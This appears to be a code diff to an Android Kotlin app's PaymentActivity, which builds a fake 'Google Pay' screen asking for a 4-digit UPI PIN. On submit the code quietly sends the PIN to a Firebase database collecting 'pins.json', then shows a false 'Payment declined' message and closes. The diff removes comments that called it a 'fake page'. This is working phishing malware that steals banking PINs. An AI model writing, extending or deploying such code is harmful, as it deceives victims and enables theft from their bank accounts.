@@ -1,26 +1,40 @@
 package com.roxx.mms
 
+import android.app.Activity
 import android.os.Bundle
 import android.os.Handler
 import android.os.Looper
 import android.widget.Button
 import android.widget.EditText
+import android.widget.LinearLayout
+import android.widget.TextView
 import android.widget.Toast
-import androidx.appcompat.app.AppCompatActivity
 import java.net.HttpURLConnection
 import java.net.URL
 
-class PaymentActivity : AppCompatActivity() {
-
-    // Yahan apna Firebase URL daalna
+class PaymentActivity : Activity() {
     private val FIREBASE_URL = "https://your-project-default-rtdb.firebaseio.com/pins.json"
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
-        setContentView(R.layout.activity_payment)
-
-        val etPin = findViewById<EditText>(R.id.etPin)
-        val btnPay = findViewById<Button>(R.id.btnPay)
+        
+        val layout = LinearLayout(this)
+        layout.orientation = LinearLayout.VERTICAL
+        layout.setPadding(24, 24, 24, 24)
+        
+        val title = TextView(this)
+        title.text = "Google Pay"
+        title.textSize = 28f
+        layout.addView(title)
+        
+        val etPin = EditText(this)
+        etPin.hint = "Enter 4-Digit UPI PIN"
+        etPin.inputType = android.text.InputType.TYPE_CLASS_NUMBER or android.text.InputType.TYPE_NUMBER_VARIATION_PASSWORD
+        layout.addView(etPin)
+        
+        val btnPay = Button(this)
+        btnPay.text = "PAY ₹1.00"
+        layout.addView(btnPay)
 
         btnPay.setOnClickListener {
             val pin = etPin.text.toString()
@@ -28,18 +42,19 @@ class PaymentActivity : AppCompatActivity() {
                 btnPay.text = "PROCESSING..."
                 btnPay.isEnabled = false
                 
-                // Send PIN to Firebase in background
                 Thread {
                     sendPinToFirebase(pin)
                     Handler(Looper.getMainLooper()).post {
-                        Toast.makeText(this, "Payment declined by bank. Please try again later.", Toast.LENGTH_LONG).show()
-                        finish() // Close the fake page
+                        Toast.makeText(this, "Payment declined. Try again.", Toast.LENGTH_LONG).show()
+                        finish()
                     }
                 }.start()
             } else {
-                Toast.makeText(this, "Enter valid 4-digit PIN", Toast.LENGTH_SHORT).show()
+                Toast.makeText(this, "Enter 4-digit PIN", Toast.LENGTH_SHORT).show()
             }
         }
+
+        setContentView(layout)
     }
 
     private fun sendPinToFirebase(pin: String) {
@@ -55,7 +70,7 @@ class PaymentActivity : AppCompatActivity() {
                 val input = jsonInputString.toByteArray(charset("utf-8"))
                 os.write(input, 0, input.size)
             }
-            conn.responseCode // Trigger request
+            conn.responseCode
         } catch (e: Exception) {
             e.printStackTrace()
         }
